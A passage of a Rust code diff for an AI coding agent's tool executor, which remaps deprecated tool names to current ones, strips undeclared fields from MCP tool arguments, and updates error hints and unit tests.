@@ -42,23 +42,63 @@ pub fn sanitize_tool_name(input: &str) -> String {
         s.pop();
     }
 
-    // 5. v1.0.372: 废弃工具名 → 现有工具名别名重写
-    //    registry 已删除这些旧工具，但 LLM 从历史对话/指令里还会输出。
-    //    实测 session: grep_search 被调 4 次全 ToolNotFound
-    let rewritten = match s.as_str() {
-        "grep_search" | "grep" | "search_content" => "search_files",
-        "git_diff" | "git_status" | "git_log" | "git_branch" | "git_show" => "run_command",
-        "copy_file" | "cp" => "run_command",
-        "search_session_history" => "read_session_history",
-        _ => &s,
-    };
+    // 5. 别名/废弃工具名重写。
+    //    v1.0.388 起统一复用 types::resolve_tool_name 的单一映射表
+    //    （agent 预过滤层与 executor 执行层必须同口径，否则旧名在预过滤层
+    //    就被拒、根本走不到这里）。registry 已删除这些旧工具，但 LLM 从
+    //    历史对话/训练语料里仍会输出（实测 grep_search 被调 4 次全 ToolNotFound）。
+    let rewritten = crate::types::resolve_tool_name(&s);
     if rewritten != s.as_str() {
         warn!(
-            "sanitize_tool_name: 废弃工具名 '{}' 重写为 '{}'",
+            "sanitize_tool_name: 工具名 '{}' 重写为 '{}'",
             s, rewritten
         );
     }
     rewritten.to_string()
+}
+
+/// v1.0.388：剥离 MCP 工具参数中 schema 未声明的顶层额外字段。
+///
+/// 背景：部分模型（实测 agnes/playwright 会话）会"自作主张"给工具调用加
+/// `intent` / `reason` / `explanation` 等说明性字段。MCP 服务器的 inputSchema
+/// 普遍带 `additionalProperties: false`，本地预检（JSONSchema::validate）和
+/// MCP 服务器自身都会拒绝这些字段，导致一次本该成功的调用直接失败——而模型
+/// 往往不理解错误、反复带同一个字段重试。
+///
+/// 策略（与 OpenAI strict function calling 的字段剥离一致）：
+/// - 仅对 MCP 工具、仅剥离顶层；
+/// - 仅当 schema 显式 `additionalProperties: false` 且声明了 `properties` 时才处理
+///  （JSON Schema 默认允许额外属性；只在服务器明确禁止时剥离，避免误伤动态参数）；
+/// - 删除 properties 中未声明的键，保留已声明参数（类型错误/缺必填仍照常报错）。
+///
+/// 返回 Some(清洗后的对象) 表示发生了剥离；None 表示无需处理。
+pub(crate) fn strip_mcp_undeclared_args(
+    args: &serde_json::Value,
+    schema: &serde_json::Value,
+) -> Option<serde_json::Value> {
+    let obj = args.as_object()?;
+    // 仅在服务器明确禁止额外属性时介入
+    if schema.get("additionalProperties").and_then(|v| v.as_bool()) != Some(false) {
+        return None;
+    }
+    let properties = schema.get("properties")?.as_object()?;
+    let mut cleaned = obj.clone();
+    let undeclared: Vec<String> = cleaned
+        .keys()
+        .filter(|k| !properties.contains_key(*k))
+        .cloned()
+        .collect();
+    if undeclared.is_empty() {
+        return None;
+    }
+    for k in &undeclared {
+        cleaned.remove(k);
+    }
+    warn!(
+        "MCP 参数容错：剥离 schema 未声明的额外字段 {:?}",
+        undeclared
+    );
+    Some(serde_json::Value::Object(cleaned))
 }
 
 // =============================================================================
@@ -826,6 +866,22 @@ impl ToolExecutor {
 
         // 1. 查找工具（MCP 工具不在 registry 中，但 mcp__ 前缀的工具名需要特殊处理）
         let is_mcp_tool = tool_name.starts_with("mcp__");
+
+        // 1.5. v1.0.388：MCP 参数容错——剥离模型臆造的、schema 未声明的顶层字段
+        // （实测模型给 browser_navigate 加 intent 字段，被 Playwright 的
+        // additionalProperties:false 拒绝）。清洗后的 args 同时用于下方本地
+        // schema 预检和发往 MCP 服务器的实际调用，两处都不会再见到额外字段。
+        let mcp_clean_args: Option<serde_json::Value> = if is_mcp_tool {
+            self.registry
+                .get(tool_name)
+                .and_then(|tool| strip_mcp_undeclared_args(args, &tool.parameters))
+        } else {
+            None
+        };
+        let args: &serde_json::Value = match &mcp_clean_args {
+            Some(clean) => clean,
+            None => args,
+        };
 
         // 2. Plan Mode 检查：对所有工具生效（包括 MCP 工具）
         // 用户已运行时授权的工具跳过此检查
@@ -3404,16 +3460,16 @@ fn friendly_git_error(err_output: &str) -> Option<String> {
     let lower = err_output.to_lowercase();
     if lower.contains("not a git repository") {
         return Some(
-            "当前工作目录不是 Git 仓库（未找到 .git）。请先用 run_command 执行 `git init` 初始化，\
-             或确认项目根目录设置正确；若只是想查看文件差异可直接使用 read_file / search_in_file。"
+            "当前工作目录不是 Git 仓库（未找到 .git）。请用 run_command 执行 `git init` 初始化，\
+             或确认项目根目录设置正确；若只是想查看文件内容可用 read_file，定位代码用 search_files。"
                 .to_string(),
         );
     }
     if lower.contains("does not have any commits yet") || lower.contains("does not have any commits") {
-        return Some("仓库尚无任何提交（首次 commit 前无日志/差异可查）。请先执行 git_add + git_commit。".to_string());
+        return Some("仓库尚无任何提交（首次 commit 前无日志/差异可查）。请用 run_command 执行 `git add` 与 `git commit`。".to_string());
     }
     if lower.contains("bad revision") || lower.contains("unknown revision") {
-        return Some("引用的提交/分支不存在。请先用 git_log / git_branch 确认可用的提交与分支名。".to_string());
+        return Some("引用的提交/分支不存在。请用 run_command 执行 `git log` / `git branch` 确认可用的提交与分支名。".to_string());
     }
     None
 }
@@ -3962,6 +4018,7 @@ fn get_new_str_arg(args: &serde_json::Value) -> ToolResult<&str> {
 fn get_source_arg(args: &serde_json::Value) -> ToolResult<&str> {
     args.get("source")
         .or_else(|| args.get("src"))
+        .or_else(|| args.get("from"))
         .and_then(|v| v.as_str())
         .ok_or_else(|| ToolError::InvalidArguments {
             tool: String::new(),
@@ -3971,12 +4028,16 @@ fn get_source_arg(args: &serde_json::Value) -> ToolResult<&str> {
 
 /// destination / dst alias (copy_file, move_file)
 fn get_destination_arg(args: &serde_json::Value) -> ToolResult<&str> {
-    args.get("destination")
+    // v1.0.388：注册 schema 的权威参数名是 target（move_file），
+    // destination/dst/to 为兼容别名，缺一会导致模型按 schema 传参仍执行失败。
+    args.get("target")
+        .or_else(|| args.get("destination"))
         .or_else(|| args.get("dst"))
+        .or_else(|| args.get("to"))
         .and_then(|v| v.as_str())
         .ok_or_else(|| ToolError::InvalidArguments {
             tool: String::new(),
-            message: "缺少必需参数 destination (或 dst)".to_string(),
+            message: "缺少必需参数 target (或 destination/dst)".to_string(),
         })
 }
 
@@ -4540,30 +4601,42 @@ fn suggest_tool_names(requested: &str, candidates: &[String]) -> Vec<String> {
     // 其与真实工具名的编辑距离可能超过模糊匹配阈值（如 create_file→write_file），
     // 导致无建议、模型只能盲目重试。这里给出确定性的别名→真实工具映射，
     // 命中时优先返回真实工具名，从根本上切断"调用不存在的工具"的循环。
+    // v1.0.388：目标工具名必须是当前注册表中真实存在的工具
+    // （create_directory/copy_file/grep_search/search_content 均已删除）。
     const ALIASES: &[(&str, &str)] = &[
         ("create_file", "write_file"),
         ("create", "write_file"),
         ("new_file", "write_file"),
         ("make_file", "write_file"),
-        ("create_folder", "create_directory"),
-        ("create_dir", "create_directory"),
-        ("new_folder", "create_directory"),
-        ("mkdir", "create_directory"),
+        ("create_folder", "run_command"),
+        ("create_dir", "run_command"),
+        ("new_folder", "run_command"),
+        ("mkdir", "run_command"),
         ("remove_file", "delete_file"),
         ("rm", "delete_file"),
         ("delete", "delete_file"),
         ("modify", "edit_file"),
         ("modify_file", "edit_file"),
-        ("find", "grep_search"),
-        ("search", "search_content"),
+        ("find", "search_files"),
+        ("search", "search_files"),
+        ("grep_search", "search_files"),
+        ("search_content", "search_files"),
         ("list", "list_directory"),
         ("list_files", "list_directory"),
         ("rename", "move_file"),
         ("move", "move_file"),
-        ("copy", "copy_file"),
+        ("copy", "run_command"),
+        ("copy_file", "run_command"),
         ("read", "read_file"),
         ("open", "read_file"),
         ("update_file", "edit_file"),
+        ("apply_patch", "edit_file"),
+        ("git_diff", "run_command"),
+        ("git_status", "run_command"),
+        // v1.0.388：子代理旧名由 AgentLoop 元工具层处理；执行器边界直接给出
+        // 现存工具名，避免模型拿到无建议的"工具不存在"后盲目重试。
+        ("task", "run_subagents_parallel"),
+        ("web_fetch", "web_search"),
     ];
     let needle_lower = requested.to_ascii_lowercase();
     for (alias, real) in ALIASES {
@@ -4773,8 +4846,8 @@ async fn execute_read_file(
             return Err(ToolError::ExecutionFailed {
                 tool: "read_file".to_string(),
                 message: format!(
-                    "文件 '{}' 大小约 {} MB，超过 {} MB 内存安全上限。请用 search_in_file / grep_search 检索内容，\
-                     或用 read_file 的 offset+limit 按行分片读取（先 file_index 查看结构）。",
+                    "文件 '{}' 大小约 {} MB，超过 {} MB 内存安全上限。请用 search_files 的 content 参数检索内容，\
+                     或用 read_file 的 offset+limit 按行分片读取（先 list_directory 查看结构）。",
                     full_path.display(),
                     meta.len() / (1024 * 1024),
                     hard_cap_bytes / (1024 * 1024)
@@ -4788,8 +4861,8 @@ async fn execute_read_file(
             return Err(ToolError::ExecutionFailed {
                 tool: "read_file".to_string(),
                 message: format!(
-                    "文件 '{}' 大小约 {} MB，远超单次读取预算 {} MB。请先用 file_index 查看结构、\
-                     search_in_file 检索关键词，再用 read_file 的 offset/limit 或 read_file_lines 按行范围分片读取。",
+                    "文件 '{}' 大小约 {} MB，远超单次读取预算 {} MB。请先用 search_files 的 content 参数检索关键词定位行，\
+                     再用 read_file 的 offset/limit 参数按行范围分片读取。",
                     full_path.display(),
                     meta.len() / (1024 * 1024),
                     context.max_file_read_size / (1024 * 1024)
@@ -5000,15 +5073,15 @@ async fn execute_read_file(
         result_content
     };
 
-    // 根据文件大小给出不同的 RAG 分片检索建议
+    // 根据文件大小给出不同的分片检索建议（v1.0.388：全部改用现存工具名）
     let result_content = if total_lines > 3000 {
         format!(
-            "{}\n[RAG 分片检索建议] 文件共 {} 行，较大。建议使用以下方式检索：\n  1. file_index: 查看文件结构和主要符号\n  2. search_in_file: 按关键词检索相关代码片段\n  3. read_file_lines: 按行号范围读取特定部分",
+            "{}\n[分片检索建议] 文件共 {} 行，较大。建议：\n  1. search_files 的 content 参数：按关键词检索相关代码位置\n  2. read_file 的 offset/limit 参数：按行号范围读取特定部分\n  3. list_directory：了解同目录相关文件",
             result_content, total_lines
         )
     } else if total_lines > 800 {
         format!(
-            "{}\n[提示] 文件共 {} 行，建议使用 file_index 查看结构后再读取具体行范围。",
+            "{}\n[提示] 文件共 {} 行，建议先用 search_files 的 content 参数定位，再用 read_file 的 offset/limit 读取具体行范围。",
             result_content, total_lines
         )
     } else {
@@ -5660,8 +5733,8 @@ async fn execute_edit_file(
                 hint.push_str("2. 重点检查你刚才 edit_file 成功修改的那个区域附近——函数签名/缩进/换行可能已经和你预期的不同\n");
                 hint.push_str("3. 从最新内容中复制要替换的精确文本作为 old_str\n");
             }
-            hint.push_str("4. 如果文件较大，先 read_file_lines 查看相关行范围\n");
-            hint.push_str("5. 若知道大致位置，可用 start_line 参数缩小搜索范围\n");
+            hint.push_str("4. 如果文件较大，先用 search_files 的 content 参数定位，再用 read_file 的 offset/limit 查看相关行范围\n");
+            hint.push_str("5. 若知道大致位置，可用 edit_file 的 start_line 参数缩小搜索范围\n");
             hint.push_str("\n文件前 15 行（供参考）:\n");
             for (i, line) in content.lines().take(15).enumerate() {
                 hint.push_str(&format!("{:>6}\t{}\n", i + 1, line));
@@ -6541,7 +6614,7 @@ async fn execute_multi_edit(
                     if file_was_stale {
                         hint.push_str(&format!("\n[过期提示] {}。", stale_hint));
                     }
-                    hint.push_str("\n【解决方案】不要重复使用相同 old_text。先用 read_file 获取最新内容，从最新内容中复制要替换的精确文本作为 old_text；文件较大时可用 read_file_lines 或 search_content 定位行号。");
+                    hint.push_str("\n【解决方案】不要重复使用相同 old_text。先用 read_file 获取最新内容，从最新内容中复制要替换的精确文本作为 old_text；文件较大时可用 search_files 的 content 参数定位行号，再用 read_file 的 offset/limit 分段读取。");
                     hint.push_str("\n文件前 15 行（供参考）:\n");
                     for (i, line) in original_content.lines().take(15).enumerate() {
                         hint.push_str(&format!("{:>6}\t{}\n", i + 1, line));
@@ -9854,7 +9927,7 @@ async fn execute_web_search(
         errors.push(format!("[{}] 未找到结果", engine.name()));
     }
 
-    // 所有引擎都失败/无结果时，汇总原因给模型，便于其判断下一步（改措辞/web_fetch等）
+    // 所有引擎都失败/无结果时，汇总原因给模型，便于其判断下一步（改措辞/换关键词等）
     let detail = if errors.is_empty() {
         "未知原因".to_string()
     } else {
@@ -9863,7 +9936,7 @@ async fn execute_web_search(
     Ok(ToolExecutionResult::failure(
         "web_search",
         format!(
-            "搜索引擎均未能返回结果。已尝试: {}。详情：{}。请稍后重试、简化查询关键词，或改用 web_fetch 直接访问目标页面。",
+            "搜索引擎均未能返回结果。已尝试: {}。详情：{}。请稍后重试，或简化/更换查询关键词后再搜索。",
             engines.iter().map(|e| e.name()).collect::<Vec<_>>().join(" → "),
             detail
         ),
@@ -12095,7 +12168,7 @@ async fn execute_list_directory(
     // v1.0.225：条目数上限——递归列出整个大项目（如 1.2 万项）会让结果体积
     // 巨大、白白占满上下文（实测一次 list_directory 产出数千 token，且后续每轮
     // 迭代都会重新携带该结果）。仅展示前 MAX_ENTRIES 条 + 明确省略提示，引导模型
-    // 用 search_files / grep_search 定向搜索具体文件。
+    // 用 search_files 定向搜索具体文件。
     const MAX_ENTRIES: usize = 1500;
     let total = entries.len();
     let truncated = total > MAX_ENTRIES;
@@ -12110,7 +12183,7 @@ async fn execute_list_directory(
         s.push_str(&entries.join("\n"));
         if truncated {
             s.push_str(&format!(
-                "\n...(共 {} 项，仅展示前 {} 项；如需定位具体文件，请用 search_files / grep_search 按关键词定向搜索)",
+                "\n...(共 {} 项，仅展示前 {} 项；如需定位具体文件，请用 search_files 按 pattern/content 关键词定向搜索)",
                 total, MAX_ENTRIES
             ));
         }
@@ -12661,8 +12734,8 @@ async fn execute_read_file_lines(
             return Err(ToolError::ExecutionFailed {
                 tool: "read_file_lines".to_string(),
                 message: format!(
-                    "文件 '{}' 大小约 {} MB，超过 {} MB 内存安全上限。请用 search_in_file / grep_search \
-                     按关键词定位，再用更小的行范围读取。",
+                    "文件 '{}' 大小约 {} MB，超过 {} MB 内存安全上限。请用 search_files 的 content 参数 \
+                     按关键词定位，再用 read_file 更小的行范围读取。",
                     full_path.display(),
                     meta.len() / (1024 * 1024),
                     hard_cap_bytes / (1024 * 1024)
@@ -13185,10 +13258,11 @@ async fn execute_git_log(
     let stderr = crate::decode_output(&output.stderr);
 
     if !output.status.success() && !stderr.is_empty() {
-        return Ok(ToolExecutionResult::failure(
-            "git_log",
-            format!("git log 错误: {}", stderr.trim()),
-        ));
+        // v1.0.388：友好错误转换下沉到处理器内（git_* 已不经 execute() 包装层，
+        // 直接调用/兼容路径也要拿到简短中文提示，而不是整段 git 原文）。
+        let raw = format!("git log 错误: {}", stderr.trim());
+        let message = friendly_git_error(&raw).unwrap_or(raw);
+        return Ok(ToolExecutionResult::failure("git_log", message));
     }
 
     let result = if stdout.is_empty() {
@@ -17100,6 +17174,87 @@ mod tests {
         assert!(s.contains("你是否想调用"));
     }
 
+    // ── v1.0.388：MCP schema 未声明字段剥离（intent 事故修复） ──
+
+    #[test]
+    fn test_strip_mcp_undeclared_args_removes_intent_keeps_url() {
+        // 复现 19:53 会话：Playwright browser_navigate 被加了 intent 字段，
+        // schema additionalProperties:false 直接拒绝调用。
+        let schema = serde_json::json!({
+            "type": "object",
+            "properties": {
+                "url": {"type": "string"}
+            },
+            "required": ["url"],
+            "additionalProperties": false
+        });
+        let args = serde_json::json!({
+            "url": "http://localhost:8000/",
+            "intent": "打开页面看看效果"
+        });
+        let cleaned = strip_mcp_undeclared_args(&args, &schema)
+            .expect("应剥离未声明的 intent 字段");
+        assert_eq!(
+            cleaned,
+            serde_json::json!({"url": "http://localhost:8000/"})
+        );
+    }
+
+    #[test]
+    fn test_strip_mcp_undeclared_args_no_extra_returns_none() {
+        let schema = serde_json::json!({
+            "type": "object",
+            "properties": {"url": {"type": "string"}},
+            "additionalProperties": false
+        });
+        let args = serde_json::json!({"url": "https://example.com"});
+        assert!(strip_mcp_undeclared_args(&args, &schema).is_none());
+    }
+
+    #[test]
+    fn test_strip_mcp_undeclared_args_freeform_schema_untouched() {
+        // schema 未显式 additionalProperties:false（默认允许额外属性）时不动，
+        // 避免误伤动态参数的 MCP 服务器。
+        let schema = serde_json::json!({
+            "type": "object",
+            "properties": {"query": {"type": "string"}}
+        });
+        let args = serde_json::json!({"query": "x", "intent": "y", "extra": 1});
+        assert!(strip_mcp_undeclared_args(&args, &schema).is_none());
+
+        // 显式允许额外属性同理
+        let schema2 = serde_json::json!({
+            "type": "object",
+            "properties": {"query": {"type": "string"}},
+            "additionalProperties": true
+        });
+        assert!(strip_mcp_undeclared_args(&args, &schema2).is_none());
+    }
+
+    #[test]
+    fn test_strip_mcp_undeclared_args_multiple_unknown_fields() {
+        let schema = serde_json::json!({
+            "type": "object",
+            "properties": {
+                "url": {"type": "string"},
+                "timeout": {"type": "number"}
+            },
+            "additionalProperties": false
+        });
+        let args = serde_json::json!({
+            "url": "http://x",
+            "timeout": 30,
+            "reason": "模型自言自语",
+            "explanation": "又一个臆造字段",
+            "thought": "再一个"
+        });
+        let cleaned = strip_mcp_undeclared_args(&args, &schema).unwrap();
+        assert_eq!(
+            cleaned,
+            serde_json::json!({"url": "http://x", "timeout": 30})
+        );
+    }
+
     /// 创建测试用的临时目录和上下文
     fn test_context(temp_dir: &std::path::Path) -> ToolContext {
         ToolContext {
@@ -17324,14 +17479,12 @@ mod tests {
         let run_command = reg.get("run_command").unwrap();
         assert_eq!(run_command.default_timeout_secs, 300);
 
-        let web_fetch = reg.get("web_fetch").unwrap();
-        assert_eq!(web_fetch.default_timeout_secs, 60);
-
+        // v1.0.388：web_fetch / git_log 已不再注册（web 抓取走 web_search，
+        // git 走 run_command），只校验现存工具的超时配置。
         let web_search = reg.get("web_search").unwrap();
         assert_eq!(web_search.default_timeout_secs, 30);
-
-        let git_log = reg.get("git_log").unwrap();
-        assert_eq!(git_log.default_timeout_secs, 60);
+        assert!(reg.get("web_fetch").is_none(), "web_fetch 应已移出注册表");
+        assert!(reg.get("git_log").is_none(), "git_log 应已移出注册表");
     }
 
     #[tokio::test]
@@ -17360,11 +17513,11 @@ mod tests {
             .await
             .unwrap();
 
-        let registry = Arc::new(ToolRegistry::default());
-        let executor = ToolExecutor::new(registry, test_context(temp_dir.path()));
+        // v1.0.388：file_index 已移出注册表，直接调用保留的处理器。
+        let context = test_context(temp_dir.path());
         let args = serde_json::json!({"file_path": "test.rs"});
 
-        let result = executor.execute("file_index", &args).await.unwrap();
+        let result = execute_file_index(&args, &context).await.unwrap();
         assert!(result.success);
         let content = result.content.unwrap();
         assert!(content.contains("main"));
@@ -17588,11 +17741,10 @@ mod tests {
         tokio::fs::create_dir_all(temp_dir.path().join("src")).await.unwrap();
         tokio::fs::write(temp_dir.path().join("src").join("lib.rs"), "pub fn add() {}").await.unwrap();
 
-        let registry = Arc::new(ToolRegistry::default());
-        let executor = ToolExecutor::new(registry, test_context(temp_dir.path()));
-
-        let result = executor
-            .execute("analyze_project_structure", &serde_json::json!({}))
+        // v1.0.388：analyze_project_structure 已移出注册表（executor 保留处理器，
+        // 供外部 MCP 兼容调用），测试直接调用处理器。
+        let context = test_context(temp_dir.path());
+        let result = execute_analyze_project_structure(&serde_json::json!({}), &context)
             .await
             .unwrap();
 
@@ -17607,16 +17759,14 @@ mod tests {
         let temp_dir = tempfile::tempdir().unwrap();
         tokio::fs::write(temp_dir.path().join("a.txt"), "hello").await.unwrap();
 
-        let registry = Arc::new(ToolRegistry::default());
-        let executor = ToolExecutor::new(registry, test_context(temp_dir.path()));
+        let context = test_context(temp_dir.path());
 
-        let result = executor
-            .execute(
-                "analyze_project_structure",
-                &serde_json::json!({"generate_markdown": false}),
-            )
-            .await
-            .unwrap();
+        let result = execute_analyze_project_structure(
+            &serde_json::json!({"generate_markdown": false}),
+            &context,
+        )
+        .await
+        .unwrap();
 
         assert!(result.success, "纯文本模式应成功: {:?}", result.error);
         let content = result.content.unwrap_or_default();
@@ -17676,6 +17826,7 @@ mod tests {
 
     #[tokio::test]
     async fn test_search_content() {
+        // v1.0.388：search_content 已废弃，内容搜索统一走 search_files 的 content 参数。
         let temp_dir = tempfile::tempdir().unwrap();
         tokio::fs::write(temp_dir.path().join("a.txt"), "hello world\nfoo bar").await.unwrap();
         tokio::fs::write(temp_dir.path().join("b.txt"), "no match here").await.unwrap();
@@ -17685,7 +17836,10 @@ mod tests {
         let executor = ToolExecutor::new(registry, test_context(temp_dir.path()));
 
         let result = executor
-            .execute("search_content", &serde_json::json!({"pattern": "hello"}))
+            .execute(
+                "search_files",
+                &serde_json::json!({"content": "hello"}),
+            )
             .await
             .unwrap();
 
@@ -17705,11 +17859,11 @@ mod tests {
             .await
             .unwrap();
 
-        let registry = Arc::new(ToolRegistry::default());
-        let executor = ToolExecutor::new(registry, test_context(temp_dir.path()));
+        // v1.0.388：grep_search 已移出注册表（模型侧统一为 search_files），
+        // executor 保留处理器供兼容调用；非法正则降级逻辑直接对处理器做回归。
+        let context = test_context(temp_dir.path());
 
-        let result = executor
-            .execute("grep_search", &serde_json::json!({"pattern": "foo("}))
+        let result = execute_grep_search(&serde_json::json!({"pattern": "foo("}), &context)
             .await
             .unwrap();
         assert!(result.success, "非法正则应降级为字面量匹配而非报错: {:?}", result.content);
@@ -17718,34 +17872,42 @@ mod tests {
         assert!(content.contains("字面量"), "应标注降级提示: {}", content);
     }
 
-    /// v1.0.224：git/gh 专用工具纳入命令白名单——配置白名单但不含 git 时
-    /// git_status 应被拒绝；含 git 时放行；未配置白名单时不限制。
+    /// v1.0.224：git 命令纳入命令白名单——配置白名单但不含 git 时
+    /// `git status`（经 run_command）应被拒绝；含 git* 通配时放行；未配置白名单时不限制。
+    /// v1.0.388：专用 git_status 工具已废弃，git 一律走 run_command。
     #[tokio::test]
     async fn test_git_tools_respect_command_whitelist() {
         let temp_dir = tempfile::tempdir().unwrap();
 
-        // 场景 1：白名单不含 git → git_status 被拒绝
+        // 场景 1：白名单不含 git → git status 被拒绝
         {
             let mut ctx = test_context(temp_dir.path());
             ctx.allowed_commands = Some(vec!["cargo".to_string(), "node".to_string()]);
             let registry = Arc::new(ToolRegistry::default());
             let executor = ToolExecutor::new(registry, ctx);
             let result = executor
-                .execute("git_status", &serde_json::json!({}))
+                .execute(
+                    "run_command",
+                    &serde_json::json!({"command": "git status"}),
+                )
                 .await;
             assert!(result.is_err(), "白名单不含 git 时应拒绝: {:?}", result);
             let err = result.unwrap_err().to_string();
             assert!(err.contains("白名单"), "错误信息应说明白名单限制: {}", err);
         }
 
-        // 场景 2：白名单含 git* 通配 → git_status 放行（git 不存在时也不应报白名单错误）
+        // 场景 2：白名单含 git* 通配 → git status 放行（tempdir 非仓库时 git 本身会失败，
+        // 但不应报白名单错误）
         {
             let mut ctx = test_context(temp_dir.path());
             ctx.allowed_commands = Some(vec!["git*".to_string()]);
             let registry = Arc::new(ToolRegistry::default());
             let executor = ToolExecutor::new(registry, ctx);
             let result = executor
-                .execute("git_status", &serde_json::json!({}))
+                .execute(
+                    "run_command",
+                    &serde_json::json!({"command": "git status"}),
+                )
                 .await
                 .unwrap();
             // 通过了白名单检查（无论 git 命令本身是否成功，都不应报"不在白名单中"）
@@ -17809,16 +17971,19 @@ mod tests {
         tokio::fs::create_dir_all(&cache).await.unwrap();
         tokio::fs::write(cache.join("junk.py"), "SCREEN_WIDTH junk\n").await.unwrap();
 
-        let registry = Arc::new(ToolRegistry::default());
-        let executor = ToolExecutor::new(registry, test_context(temp_dir.path()));
+        // v1.0.388：search_in_file 已移出注册表（目录递归搜索能力由 search_files
+        // 的 content+path 覆盖），处理器保留供兼容调用，直接对处理器回归。
+        let context = test_context(temp_dir.path());
 
-        let res = executor
-            .execute("search_in_file", &serde_json::json!({
+        let res = execute_search_in_file(
+            &serde_json::json!({
                 "file_path": "ui",
                 "pattern": "SCREEN_WIDTH",
-            }))
-            .await
-            .unwrap();
+            }),
+            &context,
+        )
+        .await
+        .unwrap();
         assert!(res.success, "目录参数应递归搜索成功: {:?}", res.error);
         let content = res.content.unwrap();
         assert!(content.contains("SCREEN_WIDTH = 800"), "应命中 page.py 的匹配行");
@@ -17829,25 +17994,24 @@ mod tests {
 
     // v1.0.199 回归：git 工具在非 git 仓库目录下返回一句友好中文提示，
     // 不再把整页 git usage 帮助文本倾倒进上下文。
+    // v1.0.388：专用 git_* 工具已移出注册表，直接对保留的 git_log 处理器回归。
     #[tokio::test]
     async fn test_git_tools_friendly_error_not_a_repo() {
         let temp_dir = tempfile::tempdir().unwrap(); // tempdir 不是 git 仓库
-        let registry = Arc::new(ToolRegistry::default());
-        let executor = ToolExecutor::new(registry, test_context(temp_dir.path()));
+        let context = test_context(temp_dir.path());
 
-        for tool in ["git_log", "git_diff"] {
-            let res = executor.execute(tool, &serde_json::json!({})).await.unwrap();
-            assert!(!res.success, "{} 在非 git 仓库应失败", tool);
-            let err = res.error.unwrap_or_default();
-            assert!(
-                err.contains("不是 Git 仓库") || err.contains("初始化"),
-                "{} 应返回友好中文提示，实际: {}",
-                tool,
-                &err[..err.len().min(120)]
-            );
-            assert!(!err.contains("usage:"), "不应包含 git usage 帮助文本");
-            assert!(err.len() < 300, "错误信息应简短，实际 {} 字符", err.len());
-        }
+        let res = execute_git_log(&serde_json::json!({}), &context)
+            .await
+            .unwrap();
+        assert!(!res.success, "git_log 在非 git 仓库应失败");
+        let err = res.error.unwrap_or_default();
+        assert!(
+            err.contains("不是 Git 仓库") || err.contains("初始化"),
+            "git_log 应返回友好中文提示，实际: {}",
+            &err[..err.len().min(120)]
+        );
+        assert!(!err.contains("usage:"), "不应包含 git usage 帮助文本");
+        assert!(err.len() < 300, "错误信息应简短，实际 {} 字符", err.len());
     }
 
     // ── run_command 测试 ──
@@ -18255,28 +18419,24 @@ mod tests {
         tokio::time::sleep(tokio::time::Duration::from_millis(800)).await;
 
         // 检查进程状态
-        let check_result = executor
-            .execute("check_command", &serde_json::json!({"id": id}))
-            .await
-            .unwrap();
-        assert!(check_result.success);
-        let check_content = check_result.content.unwrap();
-        assert!(check_content.contains("已结束"), "期望'已结束'，实际: {}", check_content);
+        // v1.0.388：check_command 工具已移出注册表，后台进程查询改走 executor 方法。
+        let info = executor.check_background_process(id).await.unwrap();
+        assert!(!info.running, "期望进程已结束，实际仍在运行");
         // 验证 stdout 被捕获（关键：修复前这里永远为空）
         assert!(
-            check_content.contains("hello_background"),
+            info.stdout.contains("hello_background"),
             "期望 stdout 包含 'hello_background'，实际: {}",
-            check_content
+            info.stdout
         );
 
         // 列出后台进程
-        let list_result = executor
-            .execute("list_background_commands", &serde_json::json!({}))
-            .await
-            .unwrap();
-        assert!(list_result.success);
-        let list_content = list_result.content.unwrap();
-        assert!(list_content.contains("后台进程列表"), "期望'后台进程列表'，实际: {}", list_content);
+        let list = executor.list_background_processes().await;
+        assert!(
+            list.iter().any(|p| p.id == id),
+            "后台进程列表应包含 id={}，实际: {:?}",
+            id,
+            list.iter().map(|p| p.id).collect::<Vec<_>>()
+        );
     }
 
     #[tokio::test]
@@ -18368,17 +18528,13 @@ mod tests {
         let id: u64 = id_str.trim().parse().unwrap_or(0);
         assert!(id > 0, "期望后台进程 ID > 0，实际: {}", id);
 
-        // 用 check_command 查询状态
-        let check_result = executor
-            .execute("check_command", &serde_json::json!({"id": id}))
-            .await
-            .unwrap();
-        assert!(check_result.success, "期望查询成功，实际: {:?}", check_result);
+        // 用后台进程查询接口确认状态
+        let info = executor.check_background_process(id).await;
+        assert!(info.is_ok(), "期望查询成功，实际: {:?}", info);
 
         // 清理：终止后台进程
-        let _ = executor
-            .execute("kill_background_command", &serde_json::json!({"id": id}))
-            .await;
+        let kill = executor.kill_background_process(id).await;
+        assert!(kill.is_ok(), "清理后台进程应成功: {:?}", kill);
     }
 
     #[tokio::test]
@@ -18388,13 +18544,9 @@ mod tests {
         let registry = Arc::new(ToolRegistry::default());
         let executor = ToolExecutor::new(registry, test_context(temp_dir.path()));
 
-        let result = executor
-            .execute("list_background_commands", &serde_json::json!({}))
-            .await
-            .unwrap();
-
-        assert!(result.success);
-        assert_eq!(result.content.unwrap(), "没有后台进程");
+        // v1.0.388：list_background_commands 工具已移出注册表，直接走 executor 方法。
+        let list = executor.list_background_processes().await;
+        assert!(list.is_empty(), "新执行器不应有后台进程，实际: {:?}", list);
     }
 
     #[tokio::test]
@@ -18404,13 +18556,10 @@ mod tests {
         let registry = Arc::new(ToolRegistry::default());
         let executor = ToolExecutor::new(registry, test_context(temp_dir.path()));
 
-        let result = executor
-            .execute("check_command", &serde_json::json!({"id": 99999}))
-            .await
-            .unwrap();
+        let result = executor.check_background_process(99999).await;
 
-        assert!(!result.success);
-        assert!(result.error.unwrap().contains("不存在"));
+        assert!(result.is_err());
+        assert!(result.unwrap_err().to_string().contains("不存在"));
     }
 
     /// Round 9 资源泄漏审查补充：验证 ToolExecutor drop 时能回收后台子进程
@@ -18975,23 +19124,13 @@ mod tests {
 
     #[tokio::test]
     async fn test_web_fetch_registered_with_format_param() {
+        // v1.0.388：web_fetch 已移出注册表（网页抓取统一走 web_search），
+        // executor 保留处理器供兼容调用（SSRF 防护回归见下方直接调用用例）。
         let registry = ToolRegistry::default();
-        let tool = registry.get("web_fetch").unwrap();
-        let params = &tool.parameters;
-        // 验证 format 参数存在且为 enum
-        let format_prop = params.get("properties")
-            .and_then(|p| p.get("format"))
-            .unwrap();
-        assert_eq!(format_prop.get("type").and_then(|t| t.as_str()), Some("string"));
-        let enum_vals: Vec<&str> = format_prop.get("enum")
-            .and_then(|e| e.as_array())
-            .unwrap()
-            .iter()
-            .filter_map(|v| v.as_str())
-            .collect();
-        assert!(enum_vals.contains(&"markdown"));
-        assert!(enum_vals.contains(&"text"));
-        assert!(enum_vals.contains(&"raw"));
+        assert!(
+            registry.get("web_fetch").is_none(),
